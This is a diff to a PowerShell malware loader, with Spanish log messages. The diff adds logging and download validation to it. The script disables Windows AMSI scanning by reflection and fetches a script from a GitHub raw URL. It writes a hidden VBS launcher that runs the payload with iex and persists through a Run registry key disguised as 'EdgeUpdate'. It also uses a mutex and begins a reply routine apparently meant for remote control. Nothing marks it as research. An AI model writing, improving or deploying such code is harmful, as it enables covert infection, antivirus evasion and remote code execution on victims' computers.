@@ -5,27 +5,37 @@ $self = "$dir\b.txt"
 $vbs  = "$dir\upd.vbs"
 $off  = "$dir\.o"
 $SRC  = 'https://raw.githubusercontent.com/leorik13-booba/static/main/checkon.ps1'
+$LOG  = "$env:TEMP\beacon.log"
 
 $ErrorActionPreference = 'SilentlyContinue'
 $ProgressPreference    = 'SilentlyContinue'
 
+function L($m) { "$(Get-Date -f HH:mm:ss) $m" | Add-Content $LOG }
+L "arranque pid=$PID existe_self=$(Test-Path $self)"
+
 $B = "`$a=[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils');`$a.GetField('amsiInitFailed','NonPublic,Static').SetValue(`$null,`$true);"
 
 if (-not (Test-Path $self)) {
-    New-Item -ItemType Directory -Force $dir | Out-Null
-    $c = (New-Object Net.WebClient).DownloadString($SRC)
-    if (-not $c) { return }
-    $c | Set-Content $self -Encoding UTF8
-    $tpl = 'CreateObject("WScript.Shell").Run "powershell -NoP -W Hidden -Ep Bypass -c ""{0}iex (gc ''{1}'' -Raw)""",0'
-    Set-Content $vbs ($tpl -f $B, $self)
-    New-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'EdgeUpdate' `
-        -Value "wscript.exe `"$vbs`"" -PropertyType String -Force | Out-Null
-    Start-Process wscript.exe $vbs
+    try {
+        New-Item -ItemType Directory -Force $dir | Out-Null
+        $c = (New-Object Net.WebClient).DownloadString($SRC)
+        L "descarga len=$($c.Length)"
+        if (-not $c -or $c.Length -lt 200) { L 'descarga vacia'; return }
+        if ($c -notmatch 'EdgeUpd9') { L "contenido no es checkon: $($c.Substring(0,60))"; return }
+        $c | Set-Content $self -Encoding UTF8
+        $tpl = 'CreateObject("WScript.Shell").Run "powershell -NoP -W Hidden -Ep Bypass -c ""{0}iex (gc ''{1}'' -Raw)""",0'
+        Set-Content $vbs ($tpl -f $B, $self)
+        New-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'EdgeUpdate' `
+            -Value "wscript.exe `"$vbs`"" -PropertyType String -Force | Out-Null
+        Start-Process wscript.exe $vbs
+        L 'instalado'
+    } catch { L "ERROR install :: $_" }
     return
 }
 
 $mtx = New-Object Threading.Mutex($false, 'EdgeUpd9')
-if (-not $mtx.WaitOne(0)) { exit }
+if (-not $mtx.WaitOne(0)) { L 'mutex ocupado, salgo'; exit }
+L 'loop arriba'
 
 function Reply([string]$t) {
     if (-not $t) { $t = 'ok' }
